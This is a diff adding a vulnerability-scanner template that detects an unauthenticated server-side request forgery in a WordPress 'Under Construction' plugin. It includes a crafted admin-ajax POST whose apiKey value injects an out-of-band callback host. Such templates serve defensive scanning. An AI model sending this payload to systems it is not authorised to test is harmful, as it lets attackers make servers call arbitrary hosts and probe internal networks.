@@ -1,0 +1,53 @@
+id: wp-under-construction-ssrf
+name: Under Construction, Coming Soon & Maintenance Mode < 1.1.2 - Server Side Request Forgery (SSRF)
+author: Akincibor
+severity: high
+description: The includes/mc-get_lists.php file used the 'apiKey' POST parameter to create an https URL from it without sanitisation and called it with cURL, leading to a SSRF issue. The issue is exploitable via direct access to the affected file, and ucmm_mc_api AJAX call (available to both authenticated and unauthenticated users).
+tags:
+- ssrf
+- wp
+- wp-plugin
+- wordpress
+- unauth
+- wpscan
+- packetstorm
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/24784c84-3efd-4166-81c1-e5a266562cfc
+- https://packetstormsecurity.com/files/161576/
+info:
+  cwe-id: CWE-99
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET /wp-content/plugins/under-construction-maintenance-mode/readme.txt HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /wp-admin/admin-ajax.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    action=ucmm_mc_api&apiKey=-{{interactsh-url}}%2Ftest%2Ftest%2Ftest%3Fkey1%3Dval1%26dummy%3D'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "= Under Construction")
